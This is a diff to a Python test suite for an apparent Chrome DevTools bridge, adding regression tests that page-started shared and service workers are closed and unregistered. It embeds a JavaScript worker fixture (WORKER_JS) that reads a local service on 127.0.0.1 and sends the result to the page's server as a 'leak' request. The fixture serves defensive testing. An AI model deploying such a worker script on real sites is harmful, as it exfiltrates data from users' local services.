@@ -333,8 +333,14 @@ def test_the_bridge_works_in_a_tab_of_its_own_and_keeps_it(home: Home, user_home
     assert chrome.methods().count("Target.createTarget") == 5
     # the protocol domains the bridge uses: never Network, Storage or Browser (cookies, passwords)
     used = set(chrome.methods())
-    assert {method.split(".")[0] for method in used} <= {"Target", "Page", "Runtime", "Input", "Fetch", "Network"}
-    assert {method for method in used if method.startswith("Network.")} == {"Network.enable"}  # its events only
+    domains = {"Target", "Page", "Runtime", "Input", "Fetch", "Network", "ServiceWorker"}
+    assert {method.split(".")[0] for method in used} <= domains
+    # Network: its events and the bypass of the site's service workers; ServiceWorker: its events (and unregister)
+    assert {method for method in used if method.startswith("Network.")} == {
+        "Network.enable",
+        "Network.setBypassServiceWorker",
+    }
+    assert {method for method in used if method.startswith("ServiceWorker.")} == {"ServiceWorker.enable"}
 
 
 # --- the actions -----------------------------------------------------------------------------------------------------
@@ -1064,7 +1070,21 @@ loopback address itself (Review 1 of #1044 at c68142f, defect 1)."""
 COOKIE = "secret-httponly-cookie"
 
 
+WORKER_JS = b"""const here = new URL(self.location.href);
+const service = here.searchParams.get('svc');
+fetch('/worker-tick' + here.pathname);
+setInterval(() => fetch('/worker-tick' + here.pathname), 100);
+if (service) fetch('http://127.0.0.1:' + service + '/from-a-worker').then((r) => r.text()).then(
+  (text) => fetch('/worker-tick/leak?' + encodeURIComponent(text)), () => {});
+self.onconnect = (event) => event.ports[0].postMessage('hello');
+self.addEventListener('fetch', () => {});
+"""
+"""A shared or service worker of the test page: it ticks, reads the owner's local service (`svc`) and sends it home."""
+
+
 class _Pages(http.server.BaseHTTPRequestHandler):
+    worker_ticks: ClassVar[list[str]] = []
+    """The requests of the page's shared and service workers (`/worker-tick...`)."""
     ticks: ClassVar[list[float]] = []
     """The times of the requests to `/tick`: a timer of the page that still runs."""
     devtools: ClassVar[str] = ""
@@ -1073,10 +1093,18 @@ class _Pages(http.server.BaseHTTPRequestHandler):
     def do_GET(self) -> None:
         if self.path.startswith("/tick"):
             _Pages.ticks.append(time.monotonic())
+        if self.path.startswith("/worker-tick"):
+            _Pages.worker_ticks.append(self.path)
         if self.path == "/redirect":
             self.send_response(302)
             self.send_header("Location", _Pages.devtools)
             self.end_headers()
+            return
+        if self.path.startswith(("/shared.js", "/sw.js")):
+            self.send_response(200)
+            self.send_header("Content-Type", "text/javascript")
+            self.end_headers()
+            self.wfile.write(WORKER_JS)
             return
         self.send_response(200)
         self.send_header("Content-Type", "text/html")
@@ -1134,6 +1162,8 @@ def real_chrome(user_home: Path, monkeypatch: pytest.MonkeyPatch) -> Iterator[st
         executable = driver.chromium.executable_path
     profile = (user_home / hostchrome.ACTIVE_PORT).parent
     profile.mkdir(parents=True)
+    pages = http.server.ThreadingHTTPServer(("127.0.0.1", 0), _Pages)
+    threading.Thread(target=pages.serve_forever, daemon=True).start()
     process = subprocess.Popen(
         [
             executable,
@@ -1145,13 +1175,13 @@ def real_chrome(user_home: Path, monkeypatch: pytest.MonkeyPatch) -> Iterator[st
             f"--user-data-dir={profile}",
             f"--host-resolver-rules=MAP {HOST} 127.0.0.1, MAP probe.test 127.0.0.1, MAP probe6.test [::1],"
             " MAP rebind.test 127.0.0.1",
+            # a secure context for the test page's service worker, as an https site has
+            f"--unsafely-treat-insecure-origin-as-secure=http://{HOST}:{pages.server_address[1]}",
             "about:blank",
         ],
         stdout=subprocess.DEVNULL,
         stderr=subprocess.DEVNULL,
     )
-    pages = http.server.ThreadingHTTPServer(("127.0.0.1", 0), _Pages)
-    threading.Thread(target=pages.serve_forever, daemon=True).start()
     monkeypatch.setattr(hostchrome, "resolve", lambda host: list(NAMES.get(host, [])), raising=False)
     monkeypatch.setattr(hostchrome, "EXEMPT", frozenset({("127.0.0.1", pages.server_address[1])}), raising=False)
     try:
@@ -1449,3 +1479,108 @@ def test_names_of_this_computer_are_never_reached_by_the_real_chrome(
     assert refused(home, user_home, "host.browser.navigate", {"url": url}) == "failed"
     assert target not in _pages(user_home)
     assert not (home.path / hostchrome.TAB_FILE).exists()
+
+
+def _attached(kind: str, target: str, url: str, waiting: bool) -> Json:
+    info = {"targetId": target, "type": kind, "url": url}
+    params = {"sessionId": "W-" + target, "targetInfo": info, "waitingForDebugger": waiting}
+    return {"method": "Target.attachedToTarget", "params": params}
+
+
+def test_workers_that_start_during_an_operation_are_closed_and_their_registrations_removed(
+    home: Home, user_home: Path, chrome: FakeChrome
+) -> None:
+    """Review 1 pass 3 of #1044 at d485508, defect C: while an operation runs every shared or service worker that starts
+    is attached paused and closed before it runs; one that ran before (the owner's) is let go of; the service worker
+    registrations the operation made are unregistered after it, never one that was in use (the owner's); the tab's
+    requests bypass the site's service workers."""
+    registrations = [
+        {"registrationId": "7", "scopeURL": "https://a.example/", "isDeleted": False},
+        {"registrationId": "8", "scopeURL": "https://mail.example/", "isDeleted": False},
+        {"registrationId": "9", "scopeURL": "https://c.example/", "isDeleted": True},
+        "odd",
+    ]
+    versions = [
+        {"registrationId": "7", "scriptURL": "https://a.example/sw.js", "targetId": "SV1", "status": "installing"},
+        {"registrationId": "8", "scriptURL": "https://mail.example/sw.js", "targetId": "SV2", "status": "activated"},
+        {"registrationId": "9", "scriptURL": "https://c.example/sw.js", "status": "new"},
+        {"registrationId": "10", "scriptURL": "https://d.example/sw.js", "status": "new"},
+        "odd",
+    ]
+    chrome.network = [
+        _attached("shared_worker", "SH1", "blob:https://a.example/1234", True),
+        _attached("service_worker", "SV1", "https://a.example/sw.js", True),
+        _attached("service_worker", "SV3", "https://mail.example/sw.js", True),
+        _attached("service_worker", "SV4", "https://c.example/sw.js", True),
+        _attached("service_worker", "SV5", "https://d.example/sw.js", True),
+        _attached("service_worker", "SV0", "https://mail.example/sw.js", False),
+        _attached("page", "P9", "https://b.example/", True),
+        {"method": "Target.attachedToTarget", "params": {"targetInfo": "odd"}},
+        {"method": "ServiceWorker.workerRegistrationUpdated", "params": {"registrations": registrations}},
+        {"method": "ServiceWorker.workerVersionUpdated", "params": {"versions": versions}},
+        {"method": "ServiceWorker.workerVersionUpdated", "params": {"versions": None}},
+    ]
+    assert operate(home, user_home, "host.browser.navigate", {"url": "https://example.com/"})["ok"] is True
+    watching = next(call for call in chrome.calls if call["method"] == "Target.setAutoAttach")
+    assert "sessionId" not in watching  # the whole browser, not only the tab
+    assert watching["params"] == {
+        "autoAttach": True,
+        "waitForDebuggerOnStart": True,
+        "flatten": True,
+        "filter": hostchrome.WORKER_FILTER,
+    }
+    bypass = next(call for call in chrome.calls if call["method"] == "Network.setBypassServiceWorker")
+    assert (bypass["params"], bypass["sessionId"]) == ({"bypass": True}, "S-T1")
+    closed = [call["params"]["targetId"] for call in chrome.calls if call["method"] == "Target.closeTarget"]
+    assert closed == ["SH1", "SV1", "SV3", "SV4", "SV5"]
+    let_go = [call["params"] for call in chrome.calls if call["method"] == "Target.detachFromTarget"]
+    assert let_go == [{"sessionId": "W-SV0"}]
+    cleared = [call for call in chrome.calls if call["method"] == "Storage.clearDataForOrigin"]
+    assert [(call["params"], call["sessionId"]) for call in cleared] == [
+        ({"origin": "https://a.example", "storageTypes": "service_workers"}, "S-T1")
+    ]
+    unregistered = [call for call in chrome.calls if call["method"] == "ServiceWorker.unregister"]
+    assert [(call["params"], call["sessionId"]) for call in unregistered] == [
+        ({"scopeURL": "https://a.example/"}, "S-T1")
+    ]
+    # an operation stopped before it had a tab unregisters nothing
+    chrome.calls.clear()
+    assert refused(home, user_home, "host.browser.snapshot", {}, watch=Watch(after=1)) == "off"
+    assert "ServiceWorker.unregister" not in chrome.methods()
+
+
+def _workers(user_home: Path) -> list[str]:
+    """The shared and service workers of the test page in the real Chromium."""
+    listed = httpx.get(f"http://127.0.0.1:{_devtools_port(user_home)}/json/list", timeout=5.0).json()
+    return [str(found["url"]) for found in listed if found.get("type") in ("shared_worker", "service_worker")]
+
+
+def test_no_shared_or_service_worker_of_the_tab_runs_in_the_real_chrome(
+    home: Home, user_home: Path, real_chrome: str, service: tuple[int, int]
+) -> None:
+    """Review 1 pass 3 of #1044 at d485508, defect C, in real headless Chromium: at d485508 a SharedWorker and a service
+    worker the page started kept running while the tab was frozen and after `host off`, read the owner's local service
+    and sent it to the page's server, and the service worker's registration stayed in the profile. Now neither runs a
+    line, the local service gets nothing, and no registration is left."""
+    port4, _ = service
+    origin = real_chrome.removesuffix("/start")
+    operate(home, user_home, "host.browser.navigate", {"url": real_chrome, "snapshot": False})
+    _Pages.worker_ticks.clear()
+    blob = json.dumps(f"setInterval(() => fetch('{origin}/worker-tick/blob'), 100)")
+    starting = (
+        f"new SharedWorker('/shared.js?svc={port4}').port.start();"
+        f" new SharedWorker(URL.createObjectURL(new Blob([{blob}], {{type: 'text/javascript'}})));"
+        f" navigator.serviceWorker.register('/sw.js?svc={port4}').catch(() => null);"
+        " new Promise((resolve) => setTimeout(resolve, 1500))"
+    )
+    operate(home, user_home, "host.browser.evaluate", {"expression": starting, "snapshot": False})
+    time.sleep(2.0)
+    assert _Pages.worker_ticks == []
+    assert _Service.hits == []
+    assert [url for url in _workers(user_home) if HOST in url] == []
+    counted = "navigator.serviceWorker.getRegistrations().then((found) => found.length)"
+    assert operate(home, user_home, "host.browser.evaluate", {"expression": counted, "snapshot": False})["value"] == "0"
+    assert hostchrome.close_all(home, {}, user_home) is True  # host off
+    time.sleep(1.0)
+    assert _Pages.worker_ticks == []
+    assert [url for url in _workers(user_home) if HOST in url] == []
